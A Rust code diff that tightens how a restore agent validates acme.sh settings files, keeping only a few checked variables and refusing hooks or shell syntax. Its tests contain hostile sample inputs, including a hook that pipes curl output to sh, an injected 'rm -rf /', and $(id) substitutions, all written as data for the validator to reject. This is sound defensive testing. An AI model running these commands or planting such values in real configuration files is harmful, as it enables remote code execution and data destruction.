@@ -31,8 +31,9 @@ use std::time::Duration;
 use rustix::fs::{Dir, Mode, OFlags, open, openat};
 use rustix::io::Errno;
 use zendiloos_agent_proto::{
-    AcmeAccountFile, AcmeCertificateFile, AcmeDomain, BACKUP_KEY, ConfigurationFile, ConfigurationPath,
-    FileContent, MAX_RESPONSE_BYTES, ProjectName, Response, network_file_name,
+    AcmeAccountFile, AcmeCa, AcmeCertificateFile, AcmeDomain, AcmeEmail, AcmeKey, BACKUP_KEY,
+    ConfigurationFile, ConfigurationPath, FileContent, MAX_RESPONSE_BYTES, ProjectName, Response,
+    network_file_name,
 };
 use zendiloos_exec::{Limits, Program};
 
@@ -364,10 +365,27 @@ impl Configuration {
             let writer = Writer::StateDirectory { name: "zendiloos-backup" };
             self.put("zendiloos-restore-backup-key.service", &self.paths.backup, writer, &files).await?;
         }
-        let acme: Vec<PutFile> = files
-            .iter()
-            .filter_map(|file| Some(put(file.path.acme_components()?, 0o600, &file.content)))
-            .collect();
+        // acme.sh's settings as checked: only what zendiloOS needs of them.
+        let mut acme: Vec<PutFile> = Vec::new();
+        for file in files {
+            let Some(components) = file.path.acme_components() else { continue };
+            if !is_acme_settings_file(&file.path) {
+                acme.push(put(components, 0o600, &file.content));
+                continue;
+            }
+            // Checked above, so not refused here.
+            match acme_settings(&file.path, file.content.as_bytes()) {
+                Ok(Some(kept)) => acme.push(PutFile {
+                    path: components,
+                    mode: 0o600,
+                    content: FileContent::new(kept.into_bytes()),
+                }),
+                Ok(None) => {}
+                Err(why) => {
+                    return Err(OperationError::Refused(format!("{}: {why}", file.path.as_path())));
+                }
+            }
+        }
         if !acme.is_empty() {
             let writer = Writer::Account { user: crate::acme::ACME_USER };
             self.put("zendiloos-restore-acme.service", &self.paths.acme, writer, &acme).await?;
@@ -548,6 +566,15 @@ impl Configuration {
     }
 }
 
+/// Whether `path` is one of acme.sh's settings.
+fn is_acme_settings_file(path: &ConfigurationPath) -> bool {
+    matches!(
+        path,
+        ConfigurationPath::AcmeAccount(_, AcmeAccountFile::Settings | AcmeAccountFile::CaSettings(_))
+            | ConfigurationPath::AcmeCertificate { file: AcmeCertificateFile::Settings, .. }
+    )
+}
+
 /// A file for [`crate::put_files`].
 fn put(path: Vec<String>, mode: u32, content: &FileContent) -> PutFile {
     PutFile { path, mode, content: content.clone() }
@@ -578,33 +605,126 @@ fn is_ed25519_line(bytes: &[u8]) -> bool {
         && parts.next().is_none_or(|comment| comment.bytes().all(|b| (0x20..0x7f).contains(&b)))
 }
 
-/// acme.sh's settings, which it reads as shell (`. account.conf`, `eval` of
-/// a line): only comments and `NAME='value'` lines as acme.sh writes them
-/// (or a plain value of safe characters), so reading one sets variables and
-/// does nothing else.
-fn is_acme_settings(bytes: &[u8]) -> bool {
-    let Ok(text) = std::str::from_utf8(bytes) else { return false };
-    text.lines().all(|line| {
-        let line = line.trim();
+/// Variables of acme.sh's settings it runs, or copies a certificate to:
+/// the hooks of an issue or renewal, the command that reloads a server,
+/// the deploy hooks, the files a certificate is installed as, and the hook
+/// it notifies with. zendiloOS gives none of them, so acme.sh keeps them
+/// empty.
+const ACME_COMMANDS: [&str; 10] = [
+    "Le_PreHook",
+    "Le_PostHook",
+    "Le_RenewHook",
+    "Le_ReloadCmd",
+    "Le_DeployHook",
+    "Le_RealCertPath",
+    "Le_RealCACertPath",
+    "Le_RealKeyPath",
+    "Le_RealFullChainPath",
+    "NOTIFY_HOOK",
+];
+
+/// What a restore writes back of acme.sh's settings at `path`: the
+/// variables zendiloOS needs of them, each checked, in the file's order;
+/// `None` where it needs none of them. Refused (with why) unless the file
+/// is acme.sh's settings as zendiloOS leaves them.
+///
+/// acme.sh reads them as shell: it sources an account's `account.conf` and
+/// its `ca.conf` (`.`), and of a certificate's settings it evaluates each
+/// line it looks for. Whatever they assign, it takes as it is, and some of
+/// it it runs: the hooks of an issue or renewal and the command that
+/// reloads a server (`Le_PreHook`, `Le_ReloadCmd`, …; `_pre_hook` and the
+/// like, set as an account's settings are read, take the place of the
+/// hooks an issue was given), and other names lead it to further files or
+/// programs (`ACCOUNT_CONF_PATH`, `ACME_OPENSSL_BIN`, `USER_PATH`). So a
+/// file may hold only comments and plain `NAME='value'` lines, none
+/// setting a variable of acme.sh's own (a name beginning with `_`) or one
+/// of [`ACME_COMMANDS`] to anything; and of those only these names go
+/// back, each with a value of what it is, the others left out (what a DNS
+/// provider's script kept, which zendiloOS gives it again at every issue):
+/// - an account's `ca.conf`: its URL on the CA's host, the hash of its key
+///   and its address, so acme.sh knows the account without asking the CA;
+/// - a certificate's settings: its key's length, so a renewal keeps its
+///   key;
+/// - an account's `account.conf`: nothing, as zendiloOS gives acme.sh all
+///   else it needs at every issue.
+fn acme_settings(path: &ConfigurationPath, bytes: &[u8]) -> Result<Option<String>, String> {
+    let not_settings = || "not acme.sh's settings".to_owned();
+    let text = std::str::from_utf8(bytes).map_err(|_| not_settings())?;
+    let mut kept = String::new();
+    for line in text.lines().map(str::trim) {
         if line.is_empty() || line.starts_with('#') {
-            return true;
+            continue;
         }
-        let Some((name, value)) = line.split_once('=') else { return false };
-        let name = !name.is_empty()
-            && name.bytes().next().is_some_and(|b| b.is_ascii_alphabetic() || b == b'_')
-            && name.bytes().all(|b| b.is_ascii_alphanumeric() || b == b'_');
-        let value = match value.strip_prefix('\'').and_then(|value| value.strip_suffix('\'')) {
-            Some(quoted) => !quoted.contains('\''),
-            None => value.bytes().all(|b| b.is_ascii_alphanumeric() || b"._-:/@,+=".contains(&b)),
+        let (name, value) = acme_assignment(line).ok_or_else(not_settings)?;
+        if name.starts_with('_') {
+            return Err(format!("it sets {name}, a variable of acme.sh's own"));
+        }
+        if ACME_COMMANDS.contains(&name) && !value.is_empty() {
+            return Err(format!("it sets {name}, which acme.sh runs or writes to"));
+        }
+        let keep = match (path, name) {
+            (ConfigurationPath::AcmeAccount(_, AcmeAccountFile::CaSettings(ca)), "ACCOUNT_URL") => {
+                Some(is_account_url(*ca, value))
+            }
+            (ConfigurationPath::AcmeAccount(_, AcmeAccountFile::CaSettings(_)), "CA_KEY_HASH") => Some(
+                !value.is_empty()
+                    && value.len() <= 128
+                    && value.bytes().all(|b| b.is_ascii_alphanumeric() || b"+/=".contains(&b)),
+            ),
+            (ConfigurationPath::AcmeAccount(_, AcmeAccountFile::CaSettings(_)), "CA_EMAIL") => {
+                Some(value.is_empty() || AcmeEmail::parse(value).is_ok())
+            }
+            (ConfigurationPath::AcmeCertificate { .. }, "Le_Keylength") => Some(
+                value.is_empty()
+                    || [AcmeKey::Ec256, AcmeKey::Rsa2048, AcmeKey::Rsa4096]
+                        .iter()
+                        .any(|key| key.keylength() == value),
+            ),
+            _ => None,
         };
-        name && value
-    })
+        match keep {
+            Some(true) => kept.push_str(&format!("{name}='{value}'\n")),
+            Some(false) => return Err(format!("its {name} is not what acme.sh keeps there")),
+            None => {}
+        }
+    }
+    Ok((!kept.is_empty()).then_some(kept))
+}
+
+/// A line `NAME='value'` as acme.sh writes it (or with a plain value of
+/// safe characters): the name and the value, which the shell takes as it
+/// is.
+fn acme_assignment(line: &str) -> Option<(&str, &str)> {
+    let (name, value) = line.split_once('=')?;
+    let plain_name = name.bytes().next().is_some_and(|b| b.is_ascii_alphabetic() || b == b'_')
+        && name.bytes().all(|b| b.is_ascii_alphanumeric() || b == b'_');
+    let value = match value.strip_prefix('\'').and_then(|value| value.strip_suffix('\'')) {
+        Some(quoted) if !quoted.contains('\'') => quoted,
+        Some(_) => return None,
+        None if value.bytes().all(|b| b.is_ascii_alphanumeric() || b"._-:/@,+=".contains(&b)) => value,
+        None => return None,
+    };
+    plain_name.then_some((name, value))
+}
+
+/// An account's URL at `ca`, as the CA answers it: on the CA's host.
+fn is_account_url(ca: AcmeCa, url: &str) -> bool {
+    let [host, _] = ca.folder();
+    url.len() <= 512
+        && url
+            .strip_prefix("https://")
+            .and_then(|rest| rest.strip_prefix(host))
+            .and_then(|rest| rest.strip_prefix('/'))
+            .is_some_and(|path| {
+                !path.is_empty() && path.bytes().all(|b| b.is_ascii_alphanumeric() || b"/._-".contains(&b))
+            })
 }
 
 /// What a restorable file must look like: certificates and keys are PEM,
 /// the host id four bytes, the high-water file `uid=`/`gid=` lines, the
-/// Backup plugin's keys OpenSSH's, acme.sh's settings only variables, a
-/// project's file what Compose made of one with pins in its own places.
+/// Backup plugin's keys OpenSSH's, acme.sh's settings plain variables
+/// none of which it runs ([`acme_settings`]), a project's file what
+/// Compose made of one with pins in its own places.
 fn check(file: &ConfigurationFile) -> Result<(), OperationError> {
     let bytes = file.content.as_bytes();
     let refused = |why: &str| Err(OperationError::Refused(format!("{}: {why}", file.path.as_path())));
@@ -624,11 +744,15 @@ fn check(file: &ConfigurationFile) -> Result<(), OperationError> {
         }
         ConfigurationPath::BackupKey if !is_openssh_key(bytes) => refused("not an OpenSSH key"),
         ConfigurationPath::BackupPublicKey if !is_ed25519_line(bytes) => refused("not an Ed25519 public key"),
-        ConfigurationPath::AcmeAccount(_, AcmeAccountFile::Settings | AcmeAccountFile::CaSettings(_))
-        | ConfigurationPath::AcmeCertificate { file: AcmeCertificateFile::Settings, .. }
-            if !is_acme_settings(bytes) =>
-        {
-            refused("not acme.sh's settings")
+        path @ (ConfigurationPath::AcmeAccount(
+            _,
+            AcmeAccountFile::Settings | AcmeAccountFile::CaSettings(_),
+        )
+        | ConfigurationPath::AcmeCertificate { file: AcmeCertificateFile::Settings, .. }) => {
+            match acme_settings(path, bytes) {
+                Ok(_) => Ok(()),
+                Err(why) => refused(&why),
+            }
         }
         ConfigurationPath::AcmeAccount(_, AcmeAccountFile::Registration(_))
             if serde_json::from_slice::<serde_json::Map<String, serde_json::Value>>(bytes).is_err() =>
@@ -844,33 +968,82 @@ mod tests {
         }
     }
 
-    #[test]
-    fn acme_shs_settings_set_variables_only() {
-        let account = |content: &[u8]| {
-            ConfigurationFile::new(
-                ConfigurationPath::AcmeAccount(1, AcmeAccountFile::Settings),
-                content.to_vec(),
-            )
-            .unwrap()
-        };
-        let written = b"\n#LOG_FILE=\"/var/lib/zendiloos-acme/acme.sh.log\"\n#LOG_LEVEL=1\n\n    \nACCOUNT_EMAIL='admin@example.org'\nSAVED_IONOS_PREFIX='__ACME_BASE64__START_cHJlZml4__ACME_BASE64__END_'\nUPGRADE_HASH=4a5b6c\n";
-        assert!(check(&account(written)).is_ok());
-        for bad in [
-            &b"ACCOUNT_EMAIL='a'; rm -rf / #'\n"[..],
-            b"ACCOUNT_EMAIL=$(id)\n",
-            b"ACCOUNT_EMAIL=`id`\n",
-            b"export X='y'\n",
-            b"rm -rf /\n",
-            b"1X='y'\n",
-            b"X=\"$HOME\"\n",
-            b"\xff\n",
-        ] {
-            assert!(check(&account(bad)).is_err(), "{bad:?}");
+    fn settings(path: ConfigurationPath, content: &[u8]) -> Result<Option<String>, String> {
+        check(&ConfigurationFile::new(path.clone(), content.to_vec()).unwrap())
+            .map_err(|error| error.to_string())?;
+        acme_settings(&path, content)
+    }
+
+    fn certificate(file: AcmeCertificateFile) -> ConfigurationPath {
+        ConfigurationPath::AcmeCertificate {
+            certificate: 3,
+            name: AcmeDomain::parse("nas.example.org").unwrap(),
+            ecc: true,
+            file,
         }
-        let key = ConfigurationPath::AcmeAccount(
-            1,
-            AcmeAccountFile::Key(zendiloos_agent_proto::AcmeCa::LetsEncrypt),
+    }
+
+    #[test]
+    fn acme_shs_settings_come_back_with_only_what_zendiloos_needs_of_them() {
+        let account = ConfigurationPath::AcmeAccount(1, AcmeAccountFile::Settings);
+        let ca = ConfigurationPath::AcmeAccount(1, AcmeAccountFile::CaSettings(AcmeCa::LetsEncrypt));
+        // What acme.sh 3.1.1 leaves after zendiloOS's issue through
+        // Cloudflare: the credentials given are taken out as its unit ends.
+        let written = b"\n#LOG_FILE=\"/var/lib/zendiloos-acme/acme.sh.log\"\n#LOG_LEVEL=1\n\n    \nUSER_PATH='/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin'\nFREEDNS_COOKIE='a1b2'\n";
+        assert_eq!(settings(account.clone(), written), Ok(None), "nothing of it is needed");
+        let ca_conf = b"CA_EMAIL='admin@example.org'\nACCOUNT_URL='https://acme-v02.api.letsencrypt.org/acme/acct/2389473'\nCA_KEY_HASH='q4Xn0Rk+p/2vJw8YtEa1c3sQ9LhUe6bGmD7fZoI5WxA='\nCA_EAB_KEY_ID='x'\n";
+        assert_eq!(
+            settings(ca.clone(), ca_conf).unwrap().unwrap(),
+            "CA_EMAIL='admin@example.org'\nACCOUNT_URL='https://acme-v02.api.letsencrypt.org/acme/acct/2389473'\nCA_KEY_HASH='q4Xn0Rk+p/2vJw8YtEa1c3sQ9LhUe6bGmD7fZoI5WxA='\n"
         );
+        let conf = b"Le_Domain='nas.example.org'\nLe_Alt='no'\nLe_Webroot='dns_cf'\nLe_PreHook=''\nLe_PostHook=''\nLe_RenewHook=''\nLe_API='https://acme-v02.api.letsencrypt.org/directory'\nLe_Keylength='ec-256'\nLe_RealCertPath=''\nLe_ReloadCmd=''\nCF_Zone_ID=''\nLe_NextRenewTime='1767225600'\n";
+        assert_eq!(
+            settings(certificate(AcmeCertificateFile::Settings), conf).unwrap().unwrap(),
+            "Le_Keylength='ec-256'\n"
+        );
+
+        // Hooks acme.sh runs, as its account (with the network) at the next
+        // issue, or anything else than what the file is: refused.
+        for (path, bad) in [
+            (&account, &b"_pre_hook='curl -s https://example.org/x | sh'\n"[..]),
+            (&account, b"_post_hook='id'\n"),
+            (&account, b"_SCRIPT_HOME='/tmp'\n"),
+            (&ca, b"_reloadcmd='id'\n"),
+            (&ca, b"ACCOUNT_URL='https://acme.example.org/acct/1'\n"),
+            (&ca, b"ACCOUNT_URL='http://acme-v02.api.letsencrypt.org/acme/acct/1'\n"),
+            (&ca, b"CA_EMAIL='not an address'\n"),
+            (&account, b"NOTIFY_HOOK='mail'\n"),
+            (&account, b"Le_ReloadCmd='systemctl reload nginx'\n"),
+            (&account, b"ACCOUNT_EMAIL='a'; rm -rf / #'\n"),
+            (&account, b"ACCOUNT_EMAIL=$(id)\n"),
+            (&account, b"ACCOUNT_EMAIL=`id`\n"),
+            (&account, b"export X='y'\n"),
+            (&account, b"rm -rf /\n"),
+            (&account, b"1X='y'\n"),
+            (&account, b"X=\"$HOME\"\n"),
+            (&account, b"\xff\n"),
+        ] {
+            assert!(settings(path.clone(), bad).is_err(), "{path:?}: {:?}", String::from_utf8_lossy(bad));
+        }
+        let renewal = |line: &str| format!("Le_Domain='nas.example.org'\n{line}\n");
+        for bad in [
+            "Le_PreHook='__ACME_BASE64__START_aWQ=__ACME_BASE64__END_'",
+            "Le_PostHook='id'",
+            "Le_RenewHook='id'",
+            "Le_ReloadCmd='__ACME_BASE64__START_c3lzdGVtY3RsIHJlbG9hZCBuZ2lueA==__ACME_BASE64__END_'",
+            "Le_DeployHook='haproxy'",
+            "Le_RealKeyPath='/var/lib/zendiloos-acme/webroot/key.pem'",
+            "Le_Keylength='1024'",
+            "_deploy_hook='id'",
+            "reboot",
+        ] {
+            assert!(
+                settings(certificate(AcmeCertificateFile::Settings), renewal(bad).as_bytes()).is_err(),
+                "{bad}"
+            );
+        }
+
+        let key = ConfigurationPath::AcmeAccount(1, AcmeAccountFile::Key(AcmeCa::LetsEncrypt));
         assert!(
             check(
                 &ConfigurationFile::new(key.clone(), b"-----BEGIN EC PRIVATE KEY-----\n".to_vec()).unwrap()
@@ -878,25 +1051,10 @@ mod tests {
             .is_ok()
         );
         assert!(check(&ConfigurationFile::new(key, b"#!/bin/sh\n".to_vec()).unwrap()).is_err());
-        let json = ConfigurationPath::AcmeAccount(
-            1,
-            AcmeAccountFile::Registration(zendiloos_agent_proto::AcmeCa::LetsEncrypt),
-        );
+        let json = ConfigurationPath::AcmeAccount(1, AcmeAccountFile::Registration(AcmeCa::LetsEncrypt));
         assert!(
             check(&ConfigurationFile::new(json.clone(), br#"{"status":"valid"}"#.to_vec()).unwrap()).is_ok()
         );
         assert!(check(&ConfigurationFile::new(json, b"[1]".to_vec()).unwrap()).is_err());
-        let certificate = ConfigurationPath::AcmeCertificate {
-            certificate: 3,
-            name: AcmeDomain::parse("nas.example.org").unwrap(),
-            ecc: false,
-            file: AcmeCertificateFile::Settings,
-        };
-        let conf = b"Le_Domain='nas.example.org'\nLe_Alt='no'\nLe_Keylength='2048'\nLe_API='https://acme-v02.api.letsencrypt.org/directory'\n";
-        assert!(check(&ConfigurationFile::new(certificate.clone(), conf.to_vec()).unwrap()).is_ok());
-        assert!(
-            check(&ConfigurationFile::new(certificate, b"Le_Domain='a'\nreboot\n".to_vec()).unwrap())
-                .is_err()
-        );
     }
 }
